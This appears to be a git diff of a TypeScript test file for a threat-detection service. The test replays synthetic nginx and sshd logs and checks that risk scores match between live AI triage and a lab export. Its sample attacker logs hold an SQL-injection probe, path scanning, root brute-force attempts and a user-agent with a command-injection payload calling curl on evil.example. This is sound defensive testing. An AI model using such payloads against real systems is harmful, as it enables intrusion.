@@ -16,13 +16,22 @@ import type { AuthenticatedRequest, VerifiedUserAuth } from "../auth/auth.types.
 import { NeonAuthGuard } from "../auth/neon-auth.guard.js";
 import { deriveNeonIssuers, NeonJwksVerifier } from "../auth/neon-jwks.verifier.js";
 import type { OrgMembershipService } from "../auth/org-membership.service.js";
-import { scoreProfileHeuristic } from "../correlation/fallback-scorer.js";
+import { AiTriageService } from "../correlation/ai-triage.service.js";
+import { scoreProfileHeuristic, type ThreatAssessment } from "../correlation/fallback-scorer.js";
 import { groupEventsByIp, IpProfileReplayStore } from "../correlation/ip-profile-window.js";
+import type { IpProfileService } from "../correlation/ip-profile.service.js";
+import type { IpProfile } from "../correlation/ip-profile.types.js";
 import { buildFeatureRow, FEATURE_NAMES } from "../correlation/profile-features.js";
 import { createTestDatabaseService } from "../database/test-bun-sql.js";
+import type { HostsService } from "../hosts/hosts.service.js";
+import type { IncidentsService } from "../incidents/incidents.service.js";
+import { IngestProcessorService } from "../ingest/ingest-processor.service.js";
 import type { NormalizedEventFields } from "../ingest/normalizer/parsers.js";
 import { LogsService } from "../logs/logs.service.js";
 import { PersonalTokensService } from "../personal-tokens/personal-tokens.service.js";
+import type { RealtimeBusService } from "../realtime/realtime-bus.service.js";
+import type { SettingsService } from "../settings/settings.service.js";
+import type { MitigationsService } from "../soar/mitigations.service.js";
 import { LAB_REPLAY_WARMUP_MS, LabTrainingService } from "./lab-training.service.js";
 import { LabController } from "./lab.controller.js";
 
@@ -295,8 +304,8 @@ describe("LabTrainingService replay", () => {
       [key(at, 5), HOST_B, 8],
     ]);
     expect(rows.map((row) => row.features.distinct_hosts)).toEqual([1, 1, 2]);
-    // 5-9 SSH failures score 35 in the TypeScript rules.
-    expect(rows.map((row) => row.ruleScore)).toEqual([35, 35, 35]);
+    // 5-14 SSH failures score 34, plus 5 for trying root.
+    expect(rows.map((row) => row.ruleScore)).toEqual([39, 39, 39]);
   });
 
   it("emits one snapshot per IP touched, never for warm-up batches", async () => {
@@ -460,4 +469,119 @@ describe("LabController", () => {
     expect(request.cyberledgerUser?.organizationId).toBe(ORG_ID);
     expect(request.cyberledgerUser?.credential).toMatchObject({ scope: "read" });
   });
+});
+
+/** Raw log lines of a mixed hour, one array per agent upload. */
+function rawUploads(): string[][] {
+  const nginx = (ip: string, path: string, status: number, userAgent = "Mozilla/5.0") =>
+    `${ip} - - [19/Dec/2026:11:00:00 +0000] "GET ${path} HTTP/1.1" ${status} 12 "-" "${userAgent}"`;
+  const sshd = (ip: string, text: string) =>
+    `Dec 19 11:00:00 victim sshd[1]: ${text} from ${ip} port 40000 ssh2`;
+  const scan = Array.from({ length: 90 }, (_, i) => nginx(ATTACKER, `/dir${i}`, 404));
+  return [
+    [nginx(PERSONA, "/", 200), sshd(PERSONA, "Accepted publickey for alice")],
+    [nginx(ATTACKER, "/login?u=%27%20or%20%27", 200), nginx(PERSONA, "/api/items?page=2", 200)],
+    // The probe is early in a large batch, past the 50 events sent to the AI service.
+    [nginx(ATTACKER, "/wp-login.php", 404), ...scan],
+    [nginx(ATTACKER, "/dir1", 404)],
+    [nginx(ATTACKER, "/", 200, "$(curl evil.example)")],
+    Array.from({ length: 6 }, () => sshd(ATTACKER, "Failed password for root")),
+    [sshd(ATTACKER, "Accepted password for root")],
+  ];
+}
+
+describe.serial("live triage and lab export", () => {
+  it.each(["answers with its own score", "is down"])(
+    "give the same rule score for the same log lines when the AI service %s",
+    async (ai) => {
+      const prevUrl = process.env.AI_SERVICE_URL;
+      const prevFetch = globalThis.fetch;
+      process.env.AI_SERVICE_URL = "http://ai.internal:8000";
+      globalThis.fetch = (() =>
+        ai === "is down"
+          ? Promise.reject(new Error("connection refused"))
+          : Promise.resolve(
+              Response.json({ risk_score: 1, severity: "low", title: "Explained" }),
+            )) as unknown as typeof fetch;
+
+      const live: { ip: string; ts: string; ruleScore: number }[] = [];
+      const stored: StoredBatch[] = [];
+      const store = new IpProfileReplayStore();
+      let nowMs = Date.parse(SINCE);
+
+      class RecordingTriage extends AiTriageService {
+        override async analyzeIp(
+          ...args: [string, string, IpProfile, readonly NormalizedEventFields[]]
+        ): Promise<ThreatAssessment> {
+          const assessment = await super.analyzeIp(...args);
+          live.push({ ip: args[1], ts: key(nowMs), ruleScore: assessment.riskScore });
+          return assessment;
+        }
+      }
+      const processor = new IngestProcessorService(
+        {
+          get: () => Promise.resolve({ customFieldMappings: {}, noiseFilterEnabled: false }),
+        } as unknown as SettingsService,
+        { upsertFromIngest: () => Promise.resolve(HOST_A) } as unknown as HostsService,
+        {
+          insertBatch: (rows: NormalizedEventFields[]) => {
+            stored.push({ key: key(nowMs), hostId: HOST_A, events: rows });
+            return Promise.resolve([]);
+          },
+        } as unknown as LogsService,
+        // Proven equal to the Redis-backed service in ip-profile.service.test.ts.
+        {
+          recordBatchEvents: (org: string, host: string, events: NormalizedEventFields[]) =>
+            Promise.resolve(store.recordBatch(org, host, events, nowMs)),
+        } as unknown as IpProfileService,
+        new RecordingTriage(),
+        {
+          correlateAndUpsertIncident: () => Promise.resolve({ incident: { id: "incident" } }),
+        } as unknown as IncidentsService,
+        {} as MitigationsService,
+        {} as RealtimeBusService,
+      );
+
+      try {
+        for (const lines of rawUploads()) {
+          nowMs += MINUTE;
+          await processor.processBatch({
+            organizationId: ORG_ID,
+            apiKeyId: USER_ID,
+            receivedAt: new Date(nowMs).toISOString(),
+            hostKey: "victim",
+            hostname: "victim",
+            hostIp: null,
+            osInfo: null,
+            agentVersion: null,
+            events: lines.map((message) => ({
+              sourceLayer: message.includes("sshd[") ? ("linux_auth" as const) : ("nginx" as const),
+              serviceName: null,
+              timestamp: new Date(nowMs).toISOString(),
+              message,
+              rawData: null,
+            })),
+          });
+        }
+      } finally {
+        globalThis.fetch = prevFetch;
+        if (prevUrl === undefined) {
+          delete process.env.AI_SERVICE_URL;
+        } else {
+          process.env.AI_SERVICE_URL = prevUrl;
+        }
+      }
+
+      const { stream } = createHarness(stored, SINCE, 50);
+      const lab = rowsOf(await collect(stream({ since: SINCE, until: UNTIL })));
+
+      expect(lab.map(({ ip, ts, ruleScore }) => ({ ip, ts, ruleScore }))).toEqual(live);
+      expect(live.filter((row) => row.ip === ATTACKER).map((row) => row.ruleScore)).toEqual([
+        36, 80, 60, 66, 100, 100,
+      ]);
+      expect(live.filter((row) => row.ip === PERSONA).map((row) => row.ruleScore)).toEqual([
+        14, 14,
+      ]);
+    },
+  );
 });
